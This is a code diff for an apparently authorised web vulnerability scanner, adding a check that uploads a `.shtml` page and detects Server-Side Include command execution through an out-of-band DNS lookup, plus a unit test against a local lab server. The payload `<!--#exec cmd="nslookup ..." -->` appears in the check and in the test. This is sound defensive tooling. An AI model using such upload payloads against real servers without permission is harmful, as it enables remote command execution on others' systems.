@@ -9,10 +9,77 @@
 //!   with its script, as HTML or SVG and not as an attachment.
 //! - File path traversal: a file named `../<random>.txt` whose content is
 //!   then served from the parent of the location the answer names.
+//! - SSI injection: a `.shtml` page whose include runs a lookup of a
+//!   Collaborator name, fetched so the server parses it. Only the lookup
+//!   proves it, so it is sent only with the Collaborator.
 
 use super::*;
 
 pub struct UploadedFile;
+
+/// The Collaborator slot of the uploaded include page.
+const INCLUDE_SLOT: &str = "#req:upload-ssi";
+
+/// An id for the include page, where `req` uploads a file.
+pub(super) fn slots(req: &[u8], config: &crate::scan_config::ScanConfig) -> Vec<String> {
+    let wanted = config.check_enabled(UploadedFile.id())
+        && config.issue_allowed("SSI injection", true)
+        && with_file(&String::from_utf8_lossy(req), "x", None, "x").is_some();
+    wanted
+        .then(|| INCLUDE_SLOT.to_string())
+        .into_iter()
+        .collect()
+}
+
+/// Send the request with its file part replaced, the declared type first and
+/// then `own_type`, until the answer says where the file went. None when a
+/// request could not be sent.
+fn upload(
+    cx: &ScanCtx,
+    rec: &Recorder,
+    name: &str,
+    own_type: &str,
+    content: &str,
+) -> Option<Option<String>> {
+    for declared in [None, Some(own_type)] {
+        let up = with_file(&cx.req, name, declared, content)?;
+        let resp = rec.send(cx, name, up.as_bytes())?;
+        if let Some(loc) = stored_location(&resp, name) {
+            return Some(Some(loc));
+        }
+    }
+    Some(None)
+}
+
+/// Upload a page with an include that calls the Collaborator, and load it.
+/// The issue waits for the call.
+fn include_page(cx: &ScanCtx, rec: &Recorder) {
+    let Some((_, token, host)) = cx.oob.iter().find(|(slot, ..)| slot == INCLUDE_SLOT) else {
+        return;
+    };
+    let name = format!("zq{}.shtml", rnd_letters(10));
+    let content =
+        format!("<html><body><!--#exec cmd=\"nslookup -q=cname {host}\" --></body></html>");
+    let Some(loc) = upload(cx, rec, &name, "text/html", &content) else {
+        return;
+    };
+    let key = format!("{name} fetch");
+    if let Some(get) = loc.and_then(|loc| get_of(&cx.req, &resolve_location(&cx.req, &loc))) {
+        rec.send(cx, &key, get.as_bytes());
+    }
+    let detail = format!(
+        "The server ran the command of a Server-Side Include directive in an uploaded page: it made the lookup that only that command makes. An attacker who can upload a file can run commands on the server. Turn off the exec directive, do not parse uploaded files, and do not keep the extension an upload was sent with.<br>{}",
+        webprobe_collab::oob::delivery_sentence(
+            "The page",
+            &content,
+            &format!("the uploaded file {name}"),
+            "."
+        )
+    );
+    let proof = [rec.last(&name), rec.last(&key)];
+    let issue = mk("high", "SSI injection", &cx.entry, detail).with_evidence(evidence(proof));
+    cx.shared.oob.register(token.clone(), Some("CNAME"), issue);
+}
 
 /// The request with its first file part replaced by `filename` and
 /// `content`, or None when it has no file part.
@@ -170,6 +237,9 @@ impl RequestCheck for UploadedFile {
             return;
         }
         let rec = Recorder::default();
+        if cx.runs("SSI injection") && !cx.stopped() {
+            include_page(cx, &rec);
+        }
         if cx.runs("Cross-site scripting (stored)") {
             for (ext, ct) in [
                 ("html", "text/html"),
@@ -190,20 +260,9 @@ impl RequestCheck for UploadedFile {
                 } else {
                     format!("<html><body><script>{marker}</script></body></html>")
                 };
-                // The declared type first, then the file's own type.
-                let mut loc = None;
-                for declared in [None, Some(ct)] {
-                    let Some(up) = with_file(&cx.req, &name, declared, &content) else {
-                        return;
-                    };
-                    let Some(resp) = rec.send(cx, &name, up.as_bytes()) else {
-                        return;
-                    };
-                    loc = stored_location(&resp, &name);
-                    if loc.is_some() {
-                        break;
-                    }
-                }
+                let Some(loc) = upload(cx, &rec, &name, ct, &content) else {
+                    return;
+                };
                 let Some(loc) = loc else {
                     continue;
                 };
@@ -313,5 +372,75 @@ mod tests {
             resolve_location("POST /a/b HTTP/1.1\r\n\r\n", "http://h:1/x/../y.txt"),
             "/y.txt"
         );
+    }
+
+    #[test]
+    fn an_uploaded_include_page_is_proved_by_its_lookup() {
+        use webprobe_collab::collaborator::{DnsInteraction, InteractionDetail};
+        crate::test_checks();
+        let seen: std::sync::Arc<std::sync::Mutex<Vec<String>>> = Default::default();
+        let log = seen.clone();
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        // Keeps the file under its name and says where.
+        let port = super::super::tests::lab_serve(listener, move |_, _, raw| {
+            log.lock().unwrap().push(raw.to_string());
+            let name = (raw.split_once("filename=\""))
+                .and_then(|(_, rest)| rest.split_once('"'))
+                .map_or("", |(name, _)| name);
+            let body = format!("{{\"location\":\"/files/{name}\"}}");
+            format!(
+                "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
+                body.len()
+            )
+        });
+        let shared = crate::net::Shared::in_memory();
+        let mut cfg = crate::scan_config::ScanConfig::default();
+        for (id, ..) in crate::scan::check_catalogue() {
+            if id != UploadedFile.id() {
+                cfg.disabled_checks.insert(id.into());
+            }
+        }
+        *crate::scan_config::shared_config(&shared).lock() = cfg;
+        shared
+            .scan_cfg
+            .extra_checks
+            .store(true, std::sync::atomic::Ordering::SeqCst);
+        let req = REQ.replace("Host: a", &format!("Host: 127.0.0.1:{port}"));
+        let mut e = crate::net::HistEntry {
+            method: "POST".into(),
+            host: "127.0.0.1".into(),
+            port,
+            path: "/fu/upload".into(),
+            ..Default::default()
+        };
+        e.req_raw = req.into_bytes().into();
+        let oob: Vec<_> = crate::scan::oob_slots(&shared, &e.req_raw)
+            .into_iter()
+            .filter(|slot| slot == INCLUDE_SLOT)
+            .map(|slot| (slot, "tok0".to_string(), "tok0.oast.test".to_string()))
+            .collect();
+        assert_eq!(oob.len(), 1);
+        crate::scan::start_active_scan(shared.clone(), e, &oob, &[]);
+        shared.scan.wait_idle(None);
+        let sent = seen.lock().unwrap().join("\n");
+        let page = "<!--#exec cmd=\"nslookup -q=cname tok0.oast.test\" -->";
+        assert!(sent.contains(".shtml\"") && sent.contains(page), "{sent}");
+        assert!(
+            sent.lines()
+                .any(|l| l.starts_with("GET /files/zq") && l.contains(".shtml ")),
+            "{sent}"
+        );
+        // A plain lookup of the name proves nothing; the command's does.
+        let mut call = super::super::named_vuln_tests::lookup("tok0");
+        let plain = shared.oob.match_interactions(&[call.clone()]);
+        assert!(plain.iter().all(|i| i.name != "SSI injection"));
+        call.id = 2;
+        call.detail = InteractionDetail::Dns(DnsInteraction {
+            qname: "tok0.oast.test".into(),
+            qtype: 5,
+            raw_query: Vec::new(),
+        });
+        let found = shared.oob.match_interactions(&[call]);
+        assert_eq!(found[0].name, "SSI injection");
     }
 }
